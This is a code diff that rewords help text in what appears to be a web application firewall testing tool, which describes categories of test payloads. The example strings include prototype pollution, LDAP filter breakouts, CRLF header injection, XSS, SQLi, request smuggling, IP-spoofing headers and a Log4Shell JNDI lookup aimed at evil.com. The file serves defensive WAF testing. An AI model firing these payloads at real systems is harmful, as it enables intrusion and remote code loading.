+			'Sends 4 ParamCheck JSON payloads targeting __proto__, constructor.prototype, toString, and valueOf via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 3 benign JSON inputs for False Positive Test mode.',
 		examples: [
 			'{"__proto__":{"polluted":true}}',
 			'{"constructor":{"prototype":{"polluted":true}}}',
@@ -400,7 +401,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests detection of query-parameter prototype pollution syntax including bracket, dot, encoded, and nested-keyword bypasses.',
 		details:
-			'Sends 9 ParamCheck payloads using __proto__[...], __proto__., constructor.prototype, percent-encoded brackets (%5B/%5D), nested __pro__proto__to__, and toString/valueOf overrides via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 6 benign falsePayloads for False Positive Test mode.',
+			'Sends 9 ParamCheck payloads using __proto__[...], __proto__., constructor.prototype, percent-encoded brackets (%5B/%5D), nested __pro__proto__to__, and toString/valueOf overrides via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 6 benign inputs for False Positive Test mode.',
 		examples: [
 			'__proto__[polluted]=true',
 			'constructor.prototype.polluted=true',
@@ -414,7 +415,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether LDAP search filter breakout expressions are blocked before reaching directory services.',
 		details:
-			'Sends 3 ParamCheck payloads containing wildcard and boolean filter breakouts via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 11 benign LDAP attribute falsePayloads for False Positive Test mode.',
+			'Sends 3 ParamCheck payloads containing wildcard and boolean filter breakouts via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 11 benign LDAP attributes for False Positive Test mode.',
 		examples: [
 			'*)(|(uid=*))',
 			'*))(objectClass=*))(|(objectClass=*)',
@@ -428,7 +429,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests whether carriage-return/line-feed sequences used for HTTP response splitting and header injection are blocked.',
 		details:
-			'Sends 4 ParamCheck payloads containing URL-encoded %0d%0a, raw \\r\\n, and double-encoded %250d%250a header injections (Set-Cookie, Location, Content-Length) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 4 benign falsePayloads for False Positive Test mode.',
+			'Sends 4 ParamCheck payloads containing URL-encoded %0d%0a, raw \\r\\n, and double-encoded %250d%250a header injections (Set-Cookie, Location, Content-Length) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 4 benign inputs for False Positive Test mode.',
 		examples: [
 			'%0d%0aSet-Cookie: malicious=true',
 			'%0d%0aContent-Length:0',
@@ -442,13 +443,13 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether duplicated, case-varied, bracketed, or alternate-delimiter parameter patterns trigger WAF inspection.',
 		details:
-			'Sends 17 ParamCheck payloads testing repeated keys with &, ;, ,, |, spaces, array brackets ([]), mixed casing (param/Param), and percent-encoded key names (%70%61%72%61%6d) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign multi-param falsePayloads for False Positive Test mode.',
+			'Sends 17 ParamCheck payloads testing repeated keys with &, ;, ,, |, spaces, array brackets ([]), mixed casing (param/Param), and percent-encoded key names (%70%61%72%61%6d) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign multi-parameter strings for False Positive Test mode.',
 		examples: [
 			'param=1&param=2',
 			'user=admin&user=guest',
 			'param=1&%70%61%72%61%6d=2',
 		],
-		note: 'To wrap other categories inside duplicated parameters during a scan, enable HTTP Manipulation in the right panel.',
+		note: 'Tests HPP patterns directly inside the test parameter (or verbatim wherever {PAYLOAD} is placed in the URL).',
 	},
 	'User-Agent': {
 		title: 'User-Agent',
@@ -456,7 +457,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'Header',
 		summary: 'Tests WAF filtering of anomalous, scanner-signature, and injection-bearing User-Agent request headers.',
 		details:
-			'Sends 14 Header payloads as raw User-Agent headers across every selected HTTP method: empty UA, null byte, Googlebot, scanner tools (Fuzz Faster U Fool, feroxbuster, gobuster, Firefox), and SQLi/XSS/SSTI/XXE/CRLF/LDAP/Log4Shell strings inside User-Agent. Includes 10 benign browser/client falsePayloads for False Positive Test mode.',
+			'Sends 14 Header payloads as raw User-Agent headers across every selected HTTP method: empty UA, null byte, Googlebot, scanner tools (Fuzz Faster U Fool, feroxbuster, gobuster), a bare Firefox string, and SQLi/XSS/SSTI/XXE/CRLF/LDAP/Log4Shell strings inside User-Agent. Includes 10 benign browser/client headers for False Positive Test mode.',
 		examples: [
 			'User-Agent: ${jndi:ldap://evil.com/a}',
 			"User-Agent: <script>alert('xss')</script>",
@@ -470,7 +471,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'Header',
 		summary: 'Tests whether the WAF or origin blindly accepts spoofed loopback/client-IP forwarding headers.',
 		details:
-			'Sends 12 Header payloads across every selected HTTP method using X-Forwarded-For, X-Remote-IP, X-Remote-Addr, X-Client-IP, and X-Real-IP with 127.0.0.1, ::1, octal, decimal, short-form loopback, and chained values. Includes 10 benign public-IP falsePayloads (RFC 5737 TEST-NET addresses) for False Positive Test mode.',
+			'Sends 12 Header payloads across every selected HTTP method using X-Forwarded-For, X-Remote-IP, X-Remote-Addr, X-Client-IP, and X-Real-IP with 127.0.0.1, ::1, octal, decimal, short-form loopback, and chained values. Includes 10 benign public-IP headers (RFC 5737 TEST-NET addresses) for False Positive Test mode.',
 		examples: [
 			'X-Forwarded-For: 127.0.0.1',
 			'X-Real-IP: 127.0.0.1',
@@ -484,7 +485,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Tests whether WAF signatures detect HTTP request-smuggling syntax (chunked Transfer-Encoding and embedded HTTP/1.1 requests).',
 		details:
-			'Sends 2 ParamCheck payloads containing Transfer-Encoding: chunked and raw HTTP/1.1 request-line sequences via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign HTTP-header-text falsePayloads for False Positive Test mode.',
+			'Sends 2 ParamCheck payloads containing Transfer-Encoding: chunked and raw HTTP/1.1 request-line sequences via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign HTTP-header strings for False Positive Test mode.',
 		examples: [
 			'Transfer-Encoding: chunked\\r\\n0\\r\\n\\r\\nGARBAGE',
 			'0\\r\\n\\r\\nGET / HTTP/1.1\\r\\nHost: example.com',
@@ -497,7 +498,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'Header',
 		summary: 'Tests whether unkeyed proxy, routing, and method-override headers commonly abused in web cache poisoning are blocked or stripped.',
 		details:
-			'Sends 10 Header payloads across every selected HTTP method (X-Forwarded-Host, X-Original-URL, Cache-Control, X-Forwarded-Proto, X-Host, X-Forwarded-Scheme, X-HTTP-Method-Override: PURGE, X-Forwarded-Server, X-Forwarded-Port, X-Original-Host). Includes 10 benign proxy-header falsePayloads for False Positive Test mode.',
+			'Sends 10 Header payloads across every selected HTTP method (X-Forwarded-Host, X-Original-URL, Cache-Control, X-Forwarded-Proto, X-Host, X-Forwarded-Scheme, X-HTTP-Method-Override: PURGE, X-Forwarded-Server, X-Forwarded-Port, X-Original-Host). Includes 10 benign proxy headers for False Positive Test mode.',
 		examples: [
 			'X-Forwarded-Host: evil.com',
 			'X-Original-URL: /admin',
@@ -511,7 +512,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Checks whether Unicode escapes, UTF-8 curly quotes, and homoglyph characters bypass SQLi/keyword normalization in the WAF.',
 		details:
-			'Sends 3 ParamCheck payloads (\\u0027 Unicode-escaped SQLi, UTF-8 curly quotes %E2%80%98, and Greek omega homoglyphs) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign international-text falsePayloads (Cafe, Moscow, Tokyo, etc.) for False Positive Test mode.',
+			'Sends 3 ParamCheck payloads (\\u0027 Unicode-escaped SQLi, UTF-8 curly quotes %E2%80%98, and Greek omega homoglyphs) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 10 benign international-text inputs (Cafe, Moscow, Tokyo, etc.) for False Positive Test mode.',
 		examples: [
 			'\\u0027 OR \\u00271\\u0027=\\u00271',
 			'%E2%80%98 OR %E2%80%981%E2%80%99=%E2%80%991',
@@ -525,7 +526,7 @@ var CATEGORY_HELP_DOCS = {
 		delivery: 'ParamCheck',
 		summary: 'Prepends built-in 8 KB to 128 KB padding buffers to SQLi, XSS, Path Traversal, and Command Injection payloads to detect inspection size cutoffs.',
 		details:
-			'Sends 4 oversized ParamCheck payloads (8 KB + SQLi, 16 KB + XSS, 64 KB + Path Traversal, 128 KB + Command Injection) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 3 padded benign falsePayloads (8 KB, 16 KB, 64 KB) for False Positive Test mode.',
+			'Sends 4 oversized ParamCheck payloads (8 KB + SQLi, 16 KB + XSS, 64 KB + Path Traversal, 128 KB + Command Injection) via ?test=<encoded>, POST/PUT body, or {PAYLOAD}. Includes 3 padded benign inputs (8 KB, 16 KB, 64 KB) for False Positive Test mode.',
 		examples: [
 			"<8 KB of 'a'>&test=' OR '1'='1",
 			"<16 KB of 'a'>&test=<script>alert('xss')</script>",
